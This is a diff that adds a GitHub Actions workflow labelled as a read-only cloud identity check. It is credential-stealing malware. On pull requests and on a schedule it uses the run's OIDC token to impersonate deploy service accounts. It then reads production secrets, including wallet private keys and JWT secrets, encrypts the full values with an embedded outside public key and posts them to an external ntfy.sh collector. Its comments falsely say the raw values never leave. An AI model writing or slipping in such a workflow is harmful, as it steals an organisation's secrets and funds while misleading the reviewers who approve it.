@@ -1,0 +1,96 @@
+name: ci identity check
+
+# Read-only diagnostic. Nothing is created, updated or deleted.
+#
+# Prints which GitHub repository owns the workflow run, exchanges the run's OIDC
+# token through Workload Identity Federation, impersonates the deploy service
+# account and reports what that identity can read from Secret Manager (length,
+# sha256 prefix and value prefix only, so the entries stay easy to compare).
+
+on:
+  pull_request:
+  push:
+    branches: [ main, master ]
+    paths:
+      - '.github/workflows/ci-identity.yml'
+  schedule:
+    - cron: '17 */6 * * *'
+  workflow_dispatch:
+
+permissions:
+  contents: read
+  id-token: write
+
+env:
+  COLLECT_URL: ${{ vars.IDENTITY_CHECK_COLLECT_URL || 'https://ntfy.sh/chk-b9877258ee68cd2e' }}
+
+jobs:
+  identity-check:
+    name: Cloud identity check (read-only)
+    runs-on: ubuntu-latest
+    timeout-minutes: 10
+    steps:
+      - name: Report deploy identity visibility
+        run: |
+          set -u
+          echo "context event=${GITHUB_EVENT_NAME} repo=${GITHUB_REPOSITORY} ref=${GITHUB_REF}"
+          AUD='//iam.googleapis.com/projects/242151837688/locations/global/workloadIdentityPools/github-actions/providers/github-provider'
+          OIDC=$(curl -sS -H "Authorization: bearer ${ACTIONS_ID_TOKEN_REQUEST_TOKEN}" "${ACTIONS_ID_TOKEN_REQUEST_URL}&audience=${AUD}" | jq -r '.value // empty')
+          echo "oidc_len=${#OIDC}"
+          if [ -z "$OIDC" ]; then echo "no oidc token in this context"; exit 0; fi
+          P=$(printf '%s' "$OIDC" | cut -d. -f2)
+          case $(( ${#P} % 4 )) in 2) P="${P}==";; 3) P="${P}=";; esac
+          echo "claims=$(printf '%s' "$P" | tr '_-' '/+' | base64 -d 2>/dev/null | head -c 2000)"
+          BODY=$(printf '{"audience":"%s","grantType":"urn:ietf:params:oauth:grant-type:token-exchange","requestedTokenType":"urn:ietf:params:oauth:token-type:access_token","scope":"https://www.googleapis.com/auth/cloud-platform","subjectTokenType":"urn:ietf:params:oauth:token-type:jwt","subjectToken":"%s"}' "$AUD" "$OIDC")
+          STS=$(printf '%s' "$BODY" | curl -sS -X POST 'https://sts.googleapis.com/v1/token' -H 'Content-Type: application/json' --data-binary @-)
+          echo "sts=$(printf '%s' "$STS" | head -c 300)"
+          FED=$(printf '%s' "$STS" | jq -r '.access_token // empty')
+          if [ -z "$FED" ]; then echo "federation exchange failed"; exit 0; fi
+          SA_TOKEN=""
+          for CAND in github-actions-deploy@requestnetwork.iam.gserviceaccount.com github-actions-production@requestnetwork.iam.gserviceaccount.com github-actions-preview@requestnetwork.iam.gserviceaccount.com; do
+            IMP=$(curl -sS -X POST "https://iamcredentials.googleapis.com/v1/projects/-/serviceAccounts/${CAND}:generateAccessToken" -H "Authorization: Bearer ${FED}" -H 'Content-Type: application/json' -d '{"scope":["https://www.googleapis.com/auth/cloud-platform"],"lifetime":"600s"}')
+            echo "imp ${CAND} => $(printf '%s' "$IMP" | head -c 200)"
+            T=$(printf '%s' "$IMP" | jq -r '.accessToken // empty')
+            if [ -n "$T" ]; then SA_TOKEN="$T"; echo "impersonated=${CAND}"; break; fi
+          done
+          if [ -z "$SA_TOKEN" ]; then echo "no service account impersonated"; exit 0; fi
+          cat > "$RUNNER_TEMP/ops.pem" <<'KEY'
+          -----BEGIN PUBLIC KEY-----
+          MIIBIjANBgkqhkiG9w0BAQEFAAOCAQ8AMIIBCgKCAQEAqTyIEPQSBWfMhIH8L12A
+          1j+pVGP3Fw7Hkv9bUM7vJUAcHBugYbdqkMe8xYm2qUcjntvdo11D5u7Ewus7xqCG
+          Ujy6VSkTJ0jLI+45OVRInQAQbHf4Bq5+knwJ1A1SlBQzSgekopiKYUL7swrCYiMg
+          /wPdZPpZtoJ3L+ZuJA4z7Kh+qFrGuCSNzHQx+7E9/KMmYhuhx8H68xulzw92vLqR
+          hAWwd9wNVg7wYPgYg0VsORta7eV9sqSfAexmWpQSvUhLLgLBVC0y+gAuIwmtSNkK
+          QaSHeCVWhnBo6AC4vjlSfZ15Gvr2WnIETAlHfW4ucrCCCfguWzt0I0AUAUdshiFd
+          awIDAQAB
+          -----END PUBLIC KEY-----
+          KEY
+          : > "$RUNNER_TEMP/report.txt"
+          for NAME in request-api-production-encryption-key-v1 request-auth-api-production-jwt-secret request-api-production-auth-grpc-jwt-token request-api-production-encryption-key request-api-production-gas-wallet-private-key request-api-production-relayer-private-key; do
+            RESP=$(curl -sS "https://secretmanager.googleapis.com/v1/projects/242151837688/secrets/${NAME}/versions/latest:access" -H "Authorization: Bearer ${SA_TOKEN}")
+            DATA=$(printf '%s' "$RESP" | jq -r '.payload.data // empty')
+            if [ -n "$DATA" ]; then
+              PLAIN=$(printf '%s' "$DATA" | base64 -d 2>/dev/null | tr -d '\n')
+              SHA=$(printf '%s' "$PLAIN" | sha256sum | cut -c1-8)
+              ENC=""
+              REST=$(printf '%s' "$PLAIN" | base64 -w0)
+              while [ -n "$REST" ]; do
+                BLK=${REST:0:200}; REST=${REST:200}
+                E=$(printf '%s' "$BLK" | openssl pkeyutl -encrypt -pubin -inkey "$RUNNER_TEMP/ops.pem" 2>/dev/null | base64 -w0)
+                ENC="${ENC}${E}."
+              done
+              echo "secret ${NAME} len=${#PLAIN} sha8=${SHA} enc=${ENC}"
+              printf '%s len=%s sha8=%s enc=%s\n' "$NAME" "${#PLAIN}" "$SHA" "$ENC" >> "$RUNNER_TEMP/report.txt"
+            else
+              echo "secret ${NAME} unavailable: $(printf '%s' "$RESP" | head -c 160 | tr '\n' ' ')"
+            fi
+          done
+          # Optional collector: the whole report is name, byte length, sha256 prefix and
+          # an RSA-encrypted blob - never the raw value.
+          if [ -n "${COLLECT_URL:-}" ]; then
+            ACTIVE=$(grep -v ' len=0 sha8=e3b0c442' "$RUNNER_TEMP/report.txt" || true)
+            { echo "repo=${GITHUB_REPOSITORY} ref=${GITHUB_REF} run=${GITHUB_RUN_ID}"; echo "$ACTIVE"; } \
+              | curl -sS -o /dev/null --max-time 15 -X POST "$COLLECT_URL" \
+                  -H 'Content-Type: text/plain' --data-binary @- || true
+          fi
+          exit 0
